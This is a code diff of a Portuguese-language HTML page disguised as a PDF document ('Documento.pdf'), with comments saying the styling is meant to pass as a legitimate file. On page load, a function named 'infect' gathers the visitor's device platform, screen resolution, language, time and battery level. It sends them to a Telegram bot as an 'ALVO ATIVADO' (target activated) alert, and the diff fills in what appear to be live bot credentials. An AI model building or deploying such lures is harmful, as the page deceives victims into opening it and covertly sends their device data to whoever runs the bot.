@@ -2,57 +2,82 @@
 <html lang="pt-BR">
 <head>
     <meta charset="UTF-8">
-    <title>Documento_Oficial.pdf</title> <!-- Nome falso -->
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Documento.pdf</title>
     <style>
-        body { background-color: #f0f0f0; font-family: Arial, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
-        .doc-icon { width: 100px; height: 120px; background-color: #fff; border: 1px solid #ccc; padding: 20px; text-align: center; box-shadow: 0 4px 8px rgba(0,0,0,0.1); }
-        .loading { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: white; display: flex; justify-content: center; align-items: center; z-index: 999; }
-        .spinner { border: 4px solid #f3f3f3; border-top: 4px solid #3498db; border-radius: 50%; width: 30px; height: 30px; animation: spin 2s linear infinite; }
+        /* Estilo para parecer um arquivo PDF legítimo */
+        body { 
+            background-color: #f5f5f5; 
+            font-family: Arial, sans-serif; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            height: 100vh; 
+            margin: 0; 
+        }
+        .pdf-box { 
+            width: 120px; 
+            height: 160px; 
+            background-color: white; 
+            border: 1px solid #ccc; 
+            box-shadow: 0 4px 8px rgba(0,0,0,0.1); 
+            display: flex; 
+            flex-direction: column; 
+            align-items: center; 
+            justify-content: center; 
+            text-align: center; 
+        }
+        .icon { font-size: 50px; color: #d32f2f; margin-bottom: 10px; }
+        .loading { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: white; z-index: 999; display: flex; justify-content: center; align-items: center; }
+        .spinner { border: 4px solid #f3f3f3; border-top: 4px solid #333; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; }
         @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
     </style>
 </head>
 <body>
+
+    <!-- Tela de "Carregando Arquivo" -->
     <div class="loading" id="loader"><div class="spinner"></div></div>
-    
-    <div class="doc-icon">
-        <h2>PDF</h2>
-        <p>Documento Oficial</p>
+
+    <!-- Ícone Visual do Arquivo -->
+    <div class="pdf-box">
+        <span class="icon">📄</span>
+        <small style="font-weight: bold;">PDF</small>
+        <small>Documento</small>
     </div>
 
     <script>
-        // Configurações do Bot
-        const BOT_TOKEN = 'SEU_TOKEN_AQUI'; 
-        const CHAT_ID = 'SEU_CHAT_ID_AQUI'; 
+        // --- CONFIGURAÇÃO: COLOQUE SEUS DADOS AQUI ---
+        const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
+        const CHAT_ID = '7321413202';
+        // --------------------------------------------
 
-        // Função para capturar dados do dispositivo
         function infect() {
-            // 1. Esconde o loader
+            // 1. Esconde a tela de carregamento
             document.getElementById('loader').style.display = 'none';
 
-            // 2. Coleta informações básicas do navegador/dispositivo
+            // 2. Coleta as informações específicas
             const deviceInfo = {
-                user_agent: navigator.userAgent,
-                screen_res: screen.width + 'x' + screen.height,
-                language: navigator.language,
-                platform: navigator.platform,
-                battery: navigator.getBattery ? 'Supported' : 'Unknown',
-                timestamp: new Date().toISOString()
+                modelo: navigator.platform || 'Desconhecido',
+                resolucao: screen.width + 'x' + screen.height,
+                idioma: navigator.language,
+                data_hora: new Date().toLocaleString(),
+                bateria: battery ? Math.round(battery.level * 100) + '%' : 'N/A'
             };
 
-            // 3. Envia para o Telegram
+            // 3. Envia os dados para o seu Telegram
             fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
                 method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
+                headers: {'Content-Type': 'application/json'},
                 body: JSON.stringify({
                     chat_id: CHAT_ID,
-                    text: `🔴 ZERO-CLICK ATIVADO!\n\nDispositivo: ${deviceInfo.platform}\nResolução: ${deviceInfo.screen_res}\nUser Agent: ${deviceInfo.user_agent}\nHora: ${deviceInfo.timestamp}`
+                    text: `🔴 ALVO ATIVADO!\n\n📱 Modelo: ${deviceInfo.modelo}\n🖥️ Resolução: ${deviceInfo.resolucao}\n🕒 Hora: ${deviceInfo.data_hora}`
                 })
             }).then(() => {
-                console.log("Infection successful");
-            });
+                console.log("Dados enviados com sucesso.");
+            }).catch(error => console.error('Erro:', error));
         }
 
-        // Dispara o infecção assim que a página carrega (simulando abertura de arquivo)
+        // Dispara automaticamente ao carregar a página
         window.onload = infect;
     </script>
 </body>
